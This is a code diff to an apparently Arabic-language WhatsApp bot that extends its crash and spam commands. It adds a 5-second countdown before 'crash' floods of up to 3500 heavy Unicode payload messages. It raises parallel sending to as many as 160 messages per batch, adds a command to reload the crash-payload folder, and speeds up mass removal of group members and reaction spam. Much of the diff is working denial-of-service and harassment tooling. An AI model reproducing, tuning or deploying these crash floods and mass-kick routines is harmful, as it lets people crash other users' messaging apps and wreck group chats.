@@ -16,7 +16,7 @@ const DATA_PATH = path.join(__dirname, "extraData.json");
 const CACHE_DIR = path.join(__dirname, "media_cache");
 const AUDIO_LAUGH = path.join(__dirname, "laugh.ogg");
 const CRASH_PAYLOAD_PATH = path.join(__dirname, "crash_payload.txt");
-const KARTESH_DIR = path.join(__dirname, "kartesh_folder");
+const KARTESH_DIR = path.join(__dirname, "تي");
 const KARTESH_PAYLOAD_PATH = path.join(__dirname, "kartesh_payload.txt");
 const MAX_MSG_CACHE = 400;
 const MAX_VIDEO_DURATION_SEC = 120;
@@ -27,6 +27,7 @@ const MAX_TAYAR_COUNT = 3500;
 const MAX_RAKHAMA100_COUNT = 3500;
 const MIN_KARTESH_COUNT = 1;
 const MAX_KARTESH_COUNT = 30;
+const CRASH_COUNTDOWN_SEC = 5;
 
 const DEFAULT_OWNERS = String(process.env.BOT_OWNERS || "")
   .split(",")
@@ -102,13 +103,13 @@ const RAW_KARTESH_UNIT =
   "㜺ཽ".repeat(128);
 
 const KNOWN_COMMANDS = [
-  ".اوامر", ".امر", ".وقف", ".كراش تدمير", ".كراش", ".كرتش", ".طير", ".رخامهه", ".رخامه",
-  ".ستيكر", ".ستيكر صوتي", ".ازاله خلفيه", ".ايديت", ".mp3", ".شيل",
-  ".سحب_صوره", ".عرض", ".استرجاع_رسائل", ".استرجاع_صوره", ".استرجاع فيديو",
-  ".لصق الجروب", ".ai", ".بحث", ".زكرني", ".ترجمه", ".عكس", ".اختار",
-  ".وقت", ".تاريخ", ".جلسات", ".بروفايلي", ".توب", ".تحويل", ".بنك",
-  ".مكافاه", ".درع", ".سرقه", ".نكته", ".انصحني", ".ديني", ".رعب",
-  ".فضيحه", ".تحقيق", ".نسب_غباء", ".نسبه_ذكاء", ".نسبه_هبد", "xo", "ping"
+  ".اوامر", ".امر", ".وقف", ".كراش تدمير", ".كراش", ".كراتش", ".كرتش", ".حاله_كرتش",
+  ".طير", ".رخامهه", ".رخامه", ".ستيكر", ".ستيكر صوتي", ".ازاله خلفيه", ".ايديت",
+  ".mp3", ".شيل", ".سحب_صوره", ".عرض", ".استرجاع_رسائل", ".استرجاع_صوره",
+  ".استرجاع فيديو", ".لصق الجروب", ".ai", ".بحث", ".زكرني", ".ترجمه", ".عكس",
+  ".اختار", ".وقت", ".تاريخ", ".جلسات", ".بروفايلي", ".توب", ".تحويل", ".بنك",
+  ".مكافاه", ".درع", ".سرقه", ".نكته", ".انصحني", ".ديني", ".رعب", ".فضيحه",
+  ".تحقيق", ".نسب_غباء", ".نسبه_ذكاء", ".نسبه_هبد", "xo", "ping"
 ];
 
 let cachedCrashPayload = null;
@@ -157,7 +158,7 @@ function sanitizeKarteshText(raw = "") {
     .trim();
 }
 
-function readKarteshFolderCached() {
+function readKarteshFolderCached(forceReload = false) {
   try {
     ensureKarteshFolder();
     const files = fs
@@ -172,7 +173,7 @@ function readKarteshFolderCached() {
       })
       .join("|");
 
-    if (cachedKarteshItems !== null && sig === cachedKarteshSignature) {
+    if (!forceReload && cachedKarteshItems !== null && sig === cachedKarteshSignature) {
       return cachedKarteshItems;
     }
 
@@ -198,6 +199,21 @@ function readKarteshFolderCached() {
     console.error("KARTESH_FOLDER_READ_ERR:", err?.message || err);
     return [RAW_KARTESH_UNIT];
   }
+}
+
+function getKarteshFolderStats() {
+  ensureKarteshFolder();
+  const files = fs
+    .readdirSync(KARTESH_DIR)
+    .filter((f) => f.toLowerCase().endsWith(".txt"))
+    .sort();
+  let totalBytes = 0;
+  const details = files.map((f) => {
+    const st = fs.statSync(path.join(KARTESH_DIR, f));
+    totalBytes += st.size;
+    return `• ${f} (${(st.size / 1024).toFixed(1)} KB)`;
+  });
+  return { count: files.length, totalBytes, details };
 }
 
 function getKarteshBody(index = 0) {
@@ -375,7 +391,7 @@ function saveData(data) {
     try {
       fs.writeFileSync(DATA_PATH, JSON.stringify(memData));
     } catch {}
-  }, 2000);
+  }, 1000);
 }
 
 function norm(s = "") {
@@ -575,7 +591,7 @@ function isChatMissingError(err) {
 }
 
 async function waitInterruptible(jid, job, waitMs) {
-  const chunk = 5;
+  const chunk = 20;
   for (let waited = 0; waited < waitMs; waited += chunk) {
     if (job.cancelled || stopFlags.get(jid)) return false;
     await sleep(Math.min(chunk, waitMs - waited));
@@ -583,7 +599,7 @@ async function waitInterruptible(jid, job, waitMs) {
   return !(job.cancelled || stopFlags.get(jid));
 }
 
-function sendRocketQueue(sock, jid, total, buildItem, quotedFirst = null, concurrency = 96, batchPauseMs = 0, label = "rocket") {
+function sendRocketQueue(sock, jid, total, buildItem, quotedFirst = null, concurrency = 128, batchPauseMs = 0, label = "rocket") {
   attachChatDeleteWatchers(sock);
   stopChatQueue(jid, "replaced");
   stopFlags.set(jid, false);
@@ -624,6 +640,65 @@ function sendRocketQueue(sock, jid, total, buildItem, quotedFirst = null, concur
         if (socketDead || job.cancelled || stopFlags.get(jid)) break;
         if (cursor < total && batchPauseMs > 0) {
           if (!(await waitInterruptible(jid, job, batchPauseMs))) break;
+        }
+      }
+    } finally {
+      if (activeJobs.get(jid) === job) activeJobs.delete(jid);
+    }
+  })();
+
+  chatQueues.set(jid, runner.catch(() => {}));
+  return runner;
+}
+
+function runCountdownAndRocket(sock, jid, count, label, warningTitle, buildPayload, quotedFirst, concurrency) {
+  attachChatDeleteWatchers(sock);
+  stopChatQueue(jid, "replaced");
+  stopFlags.set(jid, false);
+
+  const job = { cancelled: false, reason: null, label, sent: 0, total: count + 1 };
+  activeJobs.set(jid, job);
+
+  const runner = (async () => {
+    try {
+      const warnMsg = [
+        "⚠️⚠️📢🩸 *تحذير نهائي // 5 ثواني ويبدأ الضخ* 🩸📢⚠️⚠️",
+        `⛔ ${warningTitle}`,
+        "      𝒁𝑨𝑰𝑵𝑶      𝑩𝑶𝑻      ",
+        `⏳ العد التنازلي: *${CRASH_COUNTDOWN_SEC} ثواني* — اكتب *.وقف* للإلغاء`
+      ].join("\n");
+
+      await sock.sendMessage(jid, { text: warnMsg }, quotedFirst ? { quoted: quotedFirst } : undefined);
+
+      for (let sec = CRASH_COUNTDOWN_SEC; sec >= 1; sec--) {
+        if (job.cancelled || stopFlags.get(jid)) return;
+        await waitInterruptible(jid, job, 1000);
+      }
+      if (job.cancelled || stopFlags.get(jid)) return;
+
+      const total = count + 1;
+      job.total = total;
+      let cursor = 0;
+      let socketDead = false;
+
+      while (cursor < total && !socketDead) {
+        if (job.cancelled || stopFlags.get(jid)) break;
+        const batchEnd = Math.min(total, cursor + concurrency);
+        const tasks = [];
+        for (let i = cursor; i < batchEnd; i++) {
+          const item = buildPayload(i);
+          const opts = i === 0 && quotedFirst ? { quoted: quotedFirst } : undefined;
+          tasks.push(sock.sendMessage(jid, item.content, opts));
+        }
+        cursor = batchEnd;
+        const results = await Promise.allSettled(tasks);
+        for (const r of results) {
+          if (r.status === "fulfilled" && r.value !== null) job.sent += 1;
+          else if (r.status === "rejected" && isChatMissingError(r.reason)) {
+            socketDead = true;
+            stopChatQueue(jid, "chat_removed_or_closed");
+            break;
+          }
         }
       }
     } finally {
@@ -872,12 +947,13 @@ function buildAllCommandsMenu() {
     "3. 🛑 .وقف / وقف",
     `4. ⚠️📢⚠️🩸 .كراش تدمير <10-${MAX_QUEUE_COUNT}>`,
     `5. ⚠️📢⚠️🩸 .كراش <10-${MAX_QUEUE_COUNT}>`,
-    `6. ⚡ .كرتش <${MIN_KARTESH_COUNT}-${MAX_KARTESH_COUNT}>`,
+    `6. ⚡ .كرتش / .كراتش <${MIN_KARTESH_COUNT}-${MAX_KARTESH_COUNT}> (مجلد تي)`,
     `7. 🦅 .طير <10-${MAX_TAYAR_COUNT}>`,
     `8. 🪨 .رخامهه [عدد - حد أقصى ${MAX_RAKHAMA100_COUNT}]`,
     "9. 🧱 .رخامه [عدد]",
     "10. ⚡ .رشق / رشق",
     "11. 🔥 .رشقق / رشقق",
+    "12. 📂 .حاله_كرتش — فحص وإعادة تحميل مجلد تي",
     "",
     "🛡️ *إدارة الجروبات:*",
     "12. 📣 منشن / .منشن",
@@ -978,13 +1054,13 @@ function buildUnifiedCommandsMenu() {
     "",
     "1️⃣ *السبام والكراش:*",
     "1. `.وقف` — إيقاف فوري لأي طابور",
-    `2. ⚠️📢⚠️🩸 \`.كراش تدمير <10-${MAX_QUEUE_COUNT}>\` — موجة 500KB صاروخ`,
-    `3. ⚠️📢⚠️🩸 \`.كراش <10-${MAX_QUEUE_COUNT}>\` — كراش صاروخ`,
-    `4. ⚠️📢⚠️🩸 \`.كرتش <${MIN_KARTESH_COUNT}-${MAX_KARTESH_COUNT}>\` — كرتش صاروخ من مجلد kartesh_folder`,
+    `2. ⚠️📢⚠️🩸 \`.كراش تدمير <10-${MAX_QUEUE_COUNT}>\` — عد 5 ثواني + موجة صاروخ`,
+    `3. ⚠️📢⚠️🩸 \`.كراش <10-${MAX_QUEUE_COUNT}>\` — عد 5 ثواني + كراش صاروخ`,
+    `4. ⚠️📢⚠️🩸 \`.كرتش / .كراتش <${MIN_KARTESH_COUNT}-${MAX_KARTESH_COUNT}>\` — كرتش صاروخ من مجلد تي`,
     `5. \`.طير <10-${MAX_TAYAR_COUNT}>\` — طيران مرقم صاروخ`,
     "6. `.رخامه [عدد]` — رخامة (افتراضي 20)",
     `7. \`.رخامهه [عدد]\` — ZAINO EL MAGAL (افتراضي 100، أقصى ${MAX_RAKHAMA100_COUNT})`,
-    "8. `.رشق` / `.رشقق` — رشق تفاعلات",
+    "8. `.رشق` / `.رشقق` — رشق تفاعلات سريع",
     "",
     "2️⃣ *إدارة الجروبات:*",
     "9. `منشن` — منشن الجميع",
@@ -1096,7 +1172,20 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
     return await sock.sendMessage(jid, { text: msg }, { quoted: m }), done(jid, ".وقف");
   }
 
-  // .كراش تدمير <10-3500> — صاروخ
+  if (cmd === ".حاله_كرتش" || cmd === ".حالة_كرتش") {
+    readKarteshFolderCached(true);
+    const stats = getKarteshFolderStats();
+    const msg = [
+      "📂 *حالة مجلد الكرتش (تي)*",
+      `• عدد ملفات .txt: ${stats.count}`,
+      `• الحجم الكلي: ${(stats.totalBytes / 1024).toFixed(1)} KB`,
+      ...(stats.details.length ? stats.details : ["• لا توجد ملفات .txt (يتم استخدام fallback)"]),
+      "• تم مسح وإعادة تحميل الكاش ✅"
+    ].join("\n");
+    return await sock.sendMessage(jid, { text: msg }, { quoted: m }), done(jid, ".حاله_كرتش");
+  }
+
+  // .كراش تدمير <10-3500> — عد 5 ثواني + صاروخ
   const crashDestroyMatch = raw.match(/^\.كراش\s+تدمير(?:\s+(\d+))?$/i);
   if (crashDestroyMatch) {
     const rawNum = crashDestroyMatch[1] ? Number(crashDestroyMatch[1]) : NaN;
@@ -1105,24 +1194,23 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
     }
     const count = clampQueueCount(rawNum, MIN_QUEUE_COUNT, MAX_QUEUE_COUNT);
     const destroyBody = getCrashDestroyBody();
-    const total = count + 1;
-    sendRocketQueue(
+    runCountdownAndRocket(
       sock,
       jid,
-      total,
+      count,
+      ".كراش تدمير",
+      "موجة التدمير الشاملة على الجلسة ⚠️📢🩸",
       (i) => i === 0
         ? { content: { text: CRASH_DESTROY_INTRO } }
         : { content: { text: `[${i}/${count}]\n${destroyBody}` } },
       m,
-      96,
-      0,
-      ".كراش تدمير"
+      144
     );
     return done(jid, ".كراش تدمير");
   }
 
-  // .كرتش <1-30> — صاروخ من kartesh_folder
-  const karteshMatch = raw.match(/^\.كرتش(?:\s+(\d+))?$/i);
+  // .كرتش / .كراتش <1-30> — صاروخ من مجلد تي
+  const karteshMatch = raw.match(/^\.كر[ا]?تش(?:\s+(\d+))?$/i);
   if (karteshMatch) {
     const rawNum = karteshMatch[1] ? Number(karteshMatch[1]) : 10;
     if (!Number.isFinite(rawNum) || rawNum < MIN_KARTESH_COUNT) {
@@ -1138,14 +1226,14 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         ? { content: { text: KARTESH_INTRO } }
         : { content: { text: `[${i}/${count}]\n${getKarteshBody(i - 1)}` } },
       m,
-      80,
+      112,
       0,
       ".كرتش"
     );
     return done(jid, ".كرتش");
   }
 
-  // .كراش <10-3500> — صاروخ
+  // .كراش <10-3500> — عد 5 ثواني + صاروخ
   const crashMatch = raw.match(/^\.كراش(?:\s+(\d+))?$/i);
   if (crashMatch) {
     const rawNum = crashMatch[1] ? Number(crashMatch[1]) : NaN;
@@ -1153,18 +1241,17 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       return await sock.sendMessage(jid, { text: `أقل عدد 10 وأعلى عدد ${MAX_QUEUE_COUNT}، مثال: .كراش 30` }, { quoted: m }), done(jid, ".كراش");
     }
     const count = clampQueueCount(rawNum, MIN_QUEUE_COUNT, MAX_QUEUE_COUNT);
-    const total = count + 1;
-    sendRocketQueue(
+    runCountdownAndRocket(
       sock,
       jid,
-      total,
+      count,
+      ".كراش",
+      "اختراق الجلسة وإغراق الذاكرة المؤقتة ⚠️📢🩸",
       (i) => i === 0
         ? { content: { text: CRASH_INTRO } }
         : { content: { text: `[${i}/${count}]\n${CRASH_BODY}` } },
       m,
-      112,
-      0,
-      ".كراش"
+      160
     );
     return done(jid, ".كراش");
   }
@@ -1183,7 +1270,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       count,
       (i) => ({ content: { text: `[${i + 1}/${count}]\n${TAYAR_BODY}` } }),
       m,
-      64,
+      112,
       0,
       ".طير"
     );
@@ -1201,7 +1288,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
       count,
       (i) => ({ content: { text: `[${i + 1}/${count}]\n${line}` } }),
       m,
-      56,
+      112,
       0,
       ".رخامهه"
     );
@@ -1225,7 +1312,7 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
         }
       }),
       m,
-      64,
+      96,
       0,
       ".رخامه"
     );
@@ -1555,9 +1642,11 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
           !isSelfUser(m, id, cleanPhone) &&
           !isProtectedDeveloper(id, cleanPhone, meta)
       );
-    for (let i = 0; i < members.length; i += 5) {
-      await sock.groupParticipantsUpdate(jid, members.slice(i, i + 5), "remove");
-      await sleep(250);
+    for (let i = 0; i < members.length; i += 10) {
+      await Promise.allSettled(
+        members.slice(i, i + 10).map((id) => sock.groupParticipantsUpdate(jid, [id], "remove"))
+      );
+      await sleep(80);
     }
     return done(jid, cmd);
   }
@@ -1586,8 +1675,18 @@ export async function handleExtraCommands({ sock, m, jid: rawJid, txt, cleanPhon
     const msg = c === 1 ? "اتفضل عايز إيه؟" : c === 2 ? "عايز إيه يعم مني هو مفيش غيري؟" : c === 3 ? "بطل رخامة شوية 😂" : (botSpamCount.set(inqKey, 0), "خلاص يا عم فهمنا 😂");
     return await sock.sendMessage(jid, { text: msg }, { quoted: m }), done(jid, cmd);
   }
-  if ([".رشقق", "رشقق"].includes(cmd)) { data.points[sender] = (data.points[sender] || 0) + 1; saveData(data); for (const e of Array(10).fill("❤️")) { try { await sock.sendMessage(jid, { react: { text: e, key: m.key } }); await sleep(25); } catch {} } return done(jid, cmd); }
-  if ([".رشق", "رشق"].includes(cmd)) { data.points[sender] = (data.points[sender] || 0) + 1; saveData(data); for (const e of ["❤️","😂","😭","👍","🔥","🤣","💔","👏","😍","⚡"]) { try { await sock.sendMessage(jid, { react: { text: e, key: m.key } }); await sleep(25); } catch {} } return done(jid, cmd); }
+  if ([".رشقق", "رشقق"].includes(cmd)) {
+    data.points[sender] = (data.points[sender] || 0) + 1;
+    saveData(data);
+    await Promise.allSettled(Array(10).fill("❤️").map((e) => sock.sendMessage(jid, { react: { text: e, key: m.key } })));
+    return done(jid, cmd);
+  }
+  if ([".رشق", "رشق"].includes(cmd)) {
+    data.points[sender] = (data.points[sender] || 0) + 1;
+    saveData(data);
+    await Promise.allSettled(["❤️","😂","😭","👍","🔥","🤣","💔","👏","😍","⚡"].map((e) => sock.sendMessage(jid, { react: { text: e, key: m.key } })));
+    return done(jid, cmd);
+  }
   if ([".نكته", "نكته"].includes(cmd)) return await sock.sendMessage(jid, { text: pick(JOKES) }, { quoted: m }), done(jid, cmd);
   if ([".انصحني", "انصحني"].includes(cmd)) return await sock.sendMessage(jid, { text: pick(ADVICE) }, { quoted: m }), done(jid, cmd);
   if ([".ديني", "ديني"].includes(cmd)) return await sock.sendMessage(jid, { text: pick(RELIGIOUS) }, { quoted: m }), done(jid, cmd);
